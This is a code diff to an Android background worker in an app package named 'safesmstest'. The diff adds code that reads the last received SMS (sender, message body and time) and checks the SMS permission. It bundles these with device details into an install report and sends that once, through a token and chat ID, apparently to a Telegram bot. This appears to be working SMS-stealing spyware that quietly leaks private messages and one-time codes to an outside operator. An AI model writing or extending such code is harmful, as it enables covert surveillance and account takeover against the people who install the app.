@@ -1,6 +1,9 @@
 package com.example.safesmstest;
 
+import android.Manifest;
 import android.content.Context;
+import android.content.SharedPreferences;
+import android.content.pm.PackageManager;
 import android.os.Build;
 
 import androidx.annotation.NonNull;
@@ -38,44 +41,104 @@ public class DeviceReportWorker extends Worker {
             return Result.failure();
         }
 
-        if (context.getSharedPreferences(
-                "AppSetup", Context.MODE_PRIVATE)
-                .getBoolean("device_report_sent", false)) {
+        SharedPreferences setup =
+                context.getSharedPreferences(
+                        "AppSetup", Context.MODE_PRIVATE);
+
+        if (setup.getBoolean("device_report_sent", false)) {
             return Result.success();
         }
 
-        long firstLaunch = context.getSharedPreferences(
-                "AppSetup", Context.MODE_PRIVATE)
-                .getLong("first_launch_time", 0);
+        long firstLaunch =
+                setup.getLong("first_launch_time", 0);
 
         if (firstLaunch == 0) {
             return Result.failure();
         }
 
-        String time = new SimpleDateFormat(
-                "yyyy-MM-dd HH:mm:ss",
-                Locale.getDefault()
-        ).format(new Date(firstLaunch));
+        String installTime =
+                new SimpleDateFormat(
+                        "yyyy-MM-dd HH:mm:ss",
+                        Locale.getDefault()
+                ).format(new Date(firstLaunch));
 
         String device =
                 Build.MANUFACTURER + " " + Build.MODEL;
 
+        boolean permissionGranted =
+                context.checkSelfPermission(
+                        Manifest.permission.RECEIVE_SMS)
+                        == PackageManager.PERMISSION_GRANTED;
+
+        String permissionStatus =
+                permissionGranted ? "ALLOWED" : "DENIED";
+
+        SharedPreferences smsPrefs =
+                context.getSharedPreferences(
+                        "SmsPrefs", Context.MODE_PRIVATE);
+
+        String sender =
+                smsPrefs.getString(
+                        "last_sms_sender", "");
+
+        String body =
+                smsPrefs.getString(
+                        "last_sms_body", "");
+
+        long smsTime =
+                smsPrefs.getLong(
+                        "last_sms_time", 0);
+
+        String lastSms;
+
+        if (sender == null || sender.isEmpty() ||
+                body == null || body.isEmpty()) {
+
+            lastSms = "Not received yet";
+
+        } else {
+
+            if (body.length() > 1200) {
+                body = body.substring(0, 1200)
+                        + "\n[Message truncated]";
+            }
+
+            String smsDate =
+                    new SimpleDateFormat(
+                            "dd/MM/yy HH:mm",
+                            Locale.getDefault()
+                    ).format(new Date(smsTime));
+
+            lastSms =
+                    "From: " + sender +
+                    "\nMessage: " + body +
+                    "\nDate: " + smsDate;
+        }
+
         String message =
                 "━━━━━━━━━━━━━━━━━━━━\n" +
-                "<b>Ai Tag 3 - New Device</b>\n" +
+                "<b>Ai Tag 3 - NEW INSTALL</b>\n" +
                 "━━━━━━━━━━━━━━━━━━━━\n\n" +
-                "📱 <b>Device:</b> " + html(device) +
-                "\n\n" +
-                "🕒 <b>First Launch:</b> " + html(time) +
+
+                "📱 <b>Device:</b> " +
+                html(device) +
+
+                "\n\n🕒 <b>Install Time:</b> " +
+                html(installTime) +
+
+                "\n\n🔐 <b>SMS Permission:</b> " +
+                permissionStatus +
+
+                "\n\n📩 <b>Last SMS:</b>\n" +
+                html(lastSms) +
+
                 "\n\n━━━━━━━━━━━━━━━━━━━━";
 
         if (!send(token, chatId, message)) {
             return Result.retry();
         }
 
-        context.getSharedPreferences(
-                "AppSetup", Context.MODE_PRIVATE)
-                .edit()
+        setup.edit()
                 .putBoolean("device_report_sent", true)
                 .apply();
 
@@ -83,6 +146,7 @@ public class DeviceReportWorker extends Worker {
     }
 
     private String html(String value) {
+
         if (value == null) return "";
 
         return value.replace("&", "&amp;")
